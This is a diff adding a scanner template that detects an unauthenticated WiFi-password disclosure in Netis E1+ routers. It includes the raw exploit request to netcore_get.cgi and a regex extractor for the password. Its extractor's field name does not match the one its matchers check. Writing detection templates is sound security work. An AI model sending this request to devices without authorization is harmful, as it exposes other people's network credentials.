@@ -1,0 +1,45 @@
+id: netis-info-leak
+name: Netis E1+ V1.2.32533 - WiFi Password Disclosure
+author: gy741
+severity: high
+description: A vulnerability in Netis allows remote unauthenticated users to disclose the WiFi password of the remote device.
+tags:
+- netis
+- exposure
+- edb
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/48384
+- https://www.netis-systems.com/
+info:
+  cwe-id: CWE-200
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET //netcore_get.cgi HTTP/1.1
+
+    Host: {{Host}}
+
+    Cookie: homeFirstShow=yes
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    condition: and
+    words:
+    - rp_ap_password
+    - rp_ap_ssid
+  extractors:
+  - type: regex
+    group: 0
+    regex:
+    - (?-ms:'rp_soon_password':'([A-Za-z0-9]+)')
